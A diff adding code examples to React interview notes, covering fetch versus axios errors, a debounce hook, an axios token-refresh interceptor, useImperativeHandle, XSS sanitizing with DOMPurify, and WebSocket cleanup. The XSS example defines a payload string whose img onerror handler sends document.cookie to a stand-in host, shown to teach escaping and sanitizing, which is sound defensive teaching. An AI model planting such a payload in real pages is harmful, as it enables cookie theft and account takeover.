@@ -1,5 +1,5 @@
-<!-- part: Interview Q&A -->
-# comprehensive list of React interview questions, categorized by section.
+<!-- part: Interview Question Banks -->
+# React Interview Questions by Category — Fundamentals to Architect Level
 > From your notes · React · updated 4 Mar 2026
 
 <!-- visual:start -->
@@ -538,3 +538,238 @@ Monorepo (Nx/TurboRepo). Strict linting rules (ESLint/Prettier). CI/CD pipelines
 
 **How to future-proof a React app?**
 Write modular code. Strictly type with TypeScript. Avoid deprecated APIs. Keep libraries updated. Use standard patterns (Hooks, Context) over custom hacks.
+
+<!-- examples:start -->
+## More examples & practice
+
+The question bank gives short text answers. Here are six questions from it whose answers are much stronger with code: fetch vs axios, debouncing, token refresh, `useImperativeHandle`, XSS sanitizing and WebSocket cleanup.
+
+### Example 1 — "Difference between fetch and axios?" (HTTP errors)
+The note says fetch does not reject on HTTP errors like 404. This shows the bug and the fix next to axios.
+```ts
+// fetch: a 404 or 500 still RESOLVES. You must check res.ok yourself.
+async function getUserFetch(id: number) {
+  const res = await fetch(`/api/users/${id}`);
+  if (!res.ok) throw new Error(`HTTP ${res.status}`);
+  return (await res.json()) as { id: number; name: string };
+}
+
+// axios: non-2xx REJECTS, and JSON is parsed for you
+import axios from "axios";
+
+async function getUserAxios(id: number) {
+  try {
+    const { data } = await axios.get<{ id: number; name: string }>(`/api/users/${id}`, {
+      timeout: 5000,
+    });
+    return data;
+  } catch (err) {
+    if (axios.isAxiosError(err)) {
+      console.error(err.response?.status, err.message);
+    }
+    throw err;
+  }
+}
+```
+```text
+GET /api/users/999  (server returns 404)
+fetch without res.ok check -> res.json() runs on the error body, UI shows wrong data
+fetch with res.ok check    -> Error: HTTP 404
+axios                      -> AxiosError: Request failed with status code 404
+```
+**Why it matters:** forgetting `res.ok` is the most common fetch bug in interviews and in real code.
+
+### Example 2 — "How do you debounce API calls?" with a custom hook
+Typing "react" should send one request, not five. The hook returns a value that only changes after the user pauses.
+```tsx
+import { useEffect, useState } from "react";
+
+export function useDebounce<T>(value: T, delayMs = 400): T {
+  const [debounced, setDebounced] = useState(value);
+
+  useEffect(() => {
+    const id = setTimeout(() => setDebounced(value), delayMs);
+    return () => clearTimeout(id); // each keystroke cancels the previous timer
+  }, [value, delayMs]);
+
+  return debounced;
+}
+
+export function Search() {
+  const [query, setQuery] = useState("");
+  const debouncedQuery = useDebounce(query);
+  const [results, setResults] = useState<string[]>([]);
+
+  useEffect(() => {
+    if (!debouncedQuery) return setResults([]);
+    const controller = new AbortController();
+    fetch(`/api/search?q=${encodeURIComponent(debouncedQuery)}`, { signal: controller.signal })
+      .then(r => r.json())
+      .then(setResults)
+      .catch(e => e.name !== "AbortError" && console.error(e));
+    return () => controller.abort(); // also solves the race condition
+  }, [debouncedQuery]);
+
+  return (
+    <>
+      <input value={query} onChange={e => setQuery(e.target.value)} />
+      <ul>{results.map(r => <li key={r}>{r}</li>)}</ul>
+    </>
+  );
+}
+```
+**Why it matters:** debounce reduces how many requests you send, and `AbortController` makes sure only the latest one can update the UI.
+
+### Example 3 — "How to implement token refresh logic?" with an axios interceptor
+The note says to pause requests, refresh and retry. The tricky part is that five parallel 401s must trigger only one refresh call.
+```ts
+import axios, { AxiosError, InternalAxiosRequestConfig } from "axios";
+
+export const api = axios.create({ baseURL: "/api", withCredentials: true });
+
+type RetryConfig = InternalAxiosRequestConfig & { _retried?: boolean };
+
+let refreshPromise: Promise<unknown> | null = null; // shared by all failed requests
+
+api.interceptors.response.use(
+  response => response,
+  async (error: AxiosError) => {
+    const original = error.config as RetryConfig | undefined;
+
+    if (error.response?.status === 401 && original && !original._retried) {
+      original._retried = true;
+
+      // First 401 starts the refresh; the others wait for the same promise
+      refreshPromise ??= axios
+        .post("/api/auth/refresh", null, { withCredentials: true })
+        .finally(() => { refreshPromise = null; });
+
+      try {
+        await refreshPromise;       // new access cookie is now set
+        return api(original);       // retry the original request once
+      } catch {
+        window.location.assign("/login"); // refresh token expired too
+      }
+    }
+    return Promise.reject(error);
+  }
+);
+```
+```text
+5 parallel requests, access token expired:
+GET /orders  -> 401
+GET /cart    -> 401   (4 more 401s)
+POST /auth/refresh   <- sent ONCE
+GET /orders  -> 200   (retried)
+GET /cart    -> 200   (retried)
+```
+> [!IMPORTANT]
+> The `_retried` flag stops an infinite loop if the retried request returns 401 again.
+
+**Why it matters:** this is a typical architect-level follow-up: "what happens when many requests fail at once?"
+
+### Example 4 — "What is useImperativeHandle?" exposing only a small API
+A parent needs to call `play()` and `pause()` on a video player, but should not get the raw `<video>` element.
+```tsx
+import { forwardRef, useImperativeHandle, useRef } from "react";
+
+export type PlayerHandle = { play: () => void; pause: () => void };
+
+export const VideoPlayer = forwardRef<PlayerHandle, { src: string }>(
+  function VideoPlayer({ src }, ref) {
+    const videoRef = useRef<HTMLVideoElement>(null);
+
+    // The parent's ref receives THIS object, not the DOM node
+    useImperativeHandle(ref, () => ({
+      play: () => { void videoRef.current?.play(); },
+      pause: () => videoRef.current?.pause(),
+    }), []);
+
+    return <video ref={videoRef} src={src} />;
+  }
+);
+
+export function Lesson() {
+  const player = useRef<PlayerHandle>(null);
+  return (
+    <>
+      <VideoPlayer ref={player} src="/intro.mp4" />
+      <button onClick={() => player.current?.play()}>Play</button>
+      <button onClick={() => player.current?.pause()}>Pause</button>
+    </>
+  );
+}
+```
+**Why it matters:** it keeps a clear public API for the child. In React 19 you can receive `ref` as a normal prop, but `useImperativeHandle` works the same way.
+
+### Example 5 — "How do you sanitize inputs / prevent XSS?" with DOMPurify
+React escapes `{text}` automatically. The danger is `dangerouslySetInnerHTML`, for example when showing HTML from a rich-text editor.
+```tsx
+import DOMPurify from "dompurify";
+
+const evil = `<p>Hello</p><img src=x onerror="fetch('https://evil.test/?c='+document.cookie)">`;
+
+// Safe by default: shown as text, tags are visible
+export const Escaped = () => <div>{evil}</div>;
+
+// DANGEROUS: the onerror handler runs
+export const Unsafe = () => <div dangerouslySetInnerHTML={{ __html: evil }} />;
+
+// OK: onerror is stripped before rendering
+export const Safe = () => (
+  <div dangerouslySetInnerHTML={{ __html: DOMPurify.sanitize(evil) }} />
+);
+```
+```text
+DOMPurify.sanitize(evil)  ->  <p>Hello</p><img src="x">
+```
+**Why it matters:** the rule is "escape by default, sanitize on every use of `dangerouslySetInnerHTML`, and also validate on the server".
+
+### Example 6 — "How to implement WebSocket updates?" and avoid leaks
+Open one socket per component mount, update state on each message, and always close it on cleanup.
+```tsx
+import { useEffect, useRef, useState } from "react";
+
+type Price = { symbol: string; price: number };
+
+export function useLivePrices(url: string) {
+  const [prices, setPrices] = useState<Record<string, number>>({});
+  const [connected, setConnected] = useState(false);
+
+  useEffect(() => {
+    const ws = new WebSocket(url);
+    ws.onopen = () => setConnected(true);
+    ws.onclose = () => setConnected(false);
+    ws.onmessage = event => {
+      const msg = JSON.parse(event.data) as Price;
+      setPrices(prev => ({ ...prev, [msg.symbol]: msg.price }));
+    };
+
+    return () => ws.close(); // unmount or url change: no leaked connection
+  }, [url]);
+
+  return { prices, connected };
+}
+
+export function Ticker() {
+  const { prices, connected } = useLivePrices("wss://example.test/prices");
+  return (
+    <>
+      <p>{connected ? "Live" : "Reconnecting..."}</p>
+      <ul>
+        {Object.entries(prices).map(([symbol, p]) => <li key={symbol}>{symbol}: {p}</li>)}
+      </ul>
+    </>
+  );
+}
+```
+**Why it matters:** this is also a direct answer to "How to handle memory leaks?" in the note: every subscription needs a cleanup.
+
+### Practice
+1. In Example 2, what happens if the user types "re" and then quickly clears the box?
+   **Answer:** The debounced value becomes `""` after the delay, the effect clears the results and returns early, and the cleanup aborts any older request.
+2. Why does Example 3 store the refresh call in a shared `refreshPromise` instead of calling refresh in every 401 handler?
+   **Answer:** Many parallel 401s would send many refresh calls, and refresh tokens are often single-use, so all but the first would fail and log the user out.
+3. Which one of `{html}` or `dangerouslySetInnerHTML={{ __html: html }}` is vulnerable to XSS, and why?
+   **Answer:** Only `dangerouslySetInnerHTML`. `{html}` is escaped into text, while the other inserts raw HTML that can contain script-running attributes.
+<!-- examples:end -->
